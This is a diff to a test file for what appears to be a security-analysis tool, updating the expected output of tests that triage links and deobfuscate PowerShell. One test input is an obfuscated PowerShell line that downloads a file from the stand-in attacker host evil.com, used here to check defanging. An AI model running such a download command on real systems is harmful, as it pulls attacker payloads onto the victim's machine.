@@ -20,7 +20,7 @@ TestRegister.addTests([
     {
         name: "SOC: Triage Email and Links without lookups",
         input: SAFELINK,
-        expectedMatch: /evil\[\.\]com.*gui\/domain\/evil\.com.*Nothing was sent out/s,
+        expectedMatch: /gui\/domain\/evil\.com.*evil\[\.\]com.*Nothing was sent out/s,
         recipeConfig: [{op: "Triage Email and Links", args: [false, false, false, 25, ""]}]
     },
     {
@@ -32,7 +32,7 @@ TestRegister.addTests([
     {
         name: "SOC: Deobfuscate PowerShell, then list its URLs",
         input: "$c.DownloadFile('ht'+'tp://evil.com/a','C:\\x')",
-        expectedMatch: /<td[^>]*>hxxp\[:\/\/\]evil\[\.\]com\/a<\/td>/,
+        expectedMatch: />hxxp\[:\/\/\]evil\[\.\]com\/a<\/span>/,
         recipeConfig: [
             {op: "Deobfuscate PowerShell", args: [false]},
             {op: "Triage Email and Links", args: [false, false, false, 25, ""]}
